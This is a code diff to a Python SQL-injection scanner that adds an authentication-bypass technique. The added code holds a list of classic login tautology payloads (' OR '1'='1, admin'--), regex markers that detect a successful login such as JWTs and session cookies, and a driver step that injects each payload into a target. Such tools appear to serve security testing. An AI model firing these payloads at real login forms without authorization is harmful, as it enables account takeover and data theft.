@@ -52,6 +52,17 @@ class SQLiTechnique(str, Enum):
     ERROR_BASED = "error-based"
     UNION_BASED = "union-based"
     BOOLEAN_BLIND = "boolean-blind"
+    AUTH_BYPASS = "auth-bypass"
+
+
+# Markers that indicate an authenticated/success response (JSON APIs + classic
+# apps). An auth-bypass is confirmed when a tautology payload makes one of these
+# appear in a response that the benign (failing) baseline did NOT contain.
+_AUTH_SUCCESS_MARKERS = [
+    r'"authentication"', r'"token"', r'\beyJ[A-Za-z0-9_-]{10,}',  # JSON/JWT
+    r'"success"\s*:\s*true', r'"roles?"\s*:', r'Set-Cookie:[^\n]*(session|auth|jwt)',
+    r'\bwelcome\b', r'\blogout\b', r'\bsign ?out\b', r'my account',
+]
 
 
 # DBMS error signatures (curated; aligned with SQLiVerifier.sql_errors). None of
@@ -200,6 +211,38 @@ def confirm_boolean(baseline_text: Optional[str], true_text: Optional[str],
 
 
 # --------------------------------------------------------------------------- #
+# Auth-bypass (login / API tautology: fail -> success)
+# --------------------------------------------------------------------------- #
+
+def auth_bypass_payloads(original_value: str) -> List[str]:
+    """Classic login/auth tautologies to flip a failing credential to success."""
+    ov = original_value
+    return [
+        f"{ov}' OR '1'='1", f"{ov}' OR 1=1-- ", f"{ov}' OR 1=1#",
+        f"{ov}'--", f"{ov}' OR '1'='1'-- ", "' OR '1'='1", "' OR 1=1-- ",
+        "admin'-- ", "admin'#",
+    ]
+
+
+def confirm_auth_bypass(baseline_text: Optional[str], injected_text: Optional[str]) -> Tuple[bool, str]:
+    """Confirmed when a tautology makes an auth/success marker appear that the
+    benign (failing) baseline did NOT contain.
+
+    FP-resistant: the baseline must LACK every success marker (i.e. it really is
+    a failed auth), and the injected response must introduce one. A reflected
+    payload cannot fake a JWT / "authentication" object, so this proves the
+    query logic was subverted, not merely echoed.
+    """
+    if not injected_text:
+        return False, ""
+    base = baseline_text or ""
+    for pattern in _AUTH_SUCCESS_MARKERS:
+        if re.search(pattern, injected_text, re.I) and not re.search(pattern, base, re.I):
+            return True, f"auth/success marker appeared only after injection: {pattern}"
+    return False, ""
+
+
+# --------------------------------------------------------------------------- #
 # Driver: probe -> type technique -> confirm execution
 # --------------------------------------------------------------------------- #
 
@@ -229,7 +272,17 @@ def probe_and_confirm_sqli(
         if dbms:
             return SQLiFinding(SQLiTechnique.ERROR_BASED, payload, 90, evidence, dbms)
 
-    # 2) union-based (needs column count; cheap ORDER BY probe) ----------------
+    # 2) auth-bypass (login/API tautology flips fail -> success) ---------------
+    # Only meaningful when the baseline is a FAILED auth (no success marker);
+    # otherwise the markers would already be present and nothing confirms.
+    if baseline_text and not any(re.search(p, baseline_text, re.I) for p in _AUTH_SUCCESS_MARKERS):
+        for payload in auth_bypass_payloads(original_value):
+            resp = inject(payload)
+            ok, evidence = confirm_auth_bypass(baseline_text, resp)
+            if ok:
+                return SQLiFinding(SQLiTechnique.AUTH_BYPASS, payload, 90, evidence, "")
+
+    # 3) union-based (needs column count; cheap ORDER BY probe) ----------------
     columns = _detect_column_count(inject, original_value, baseline_text)
     if columns:
         for payload in _union_payloads(original_value, columns):
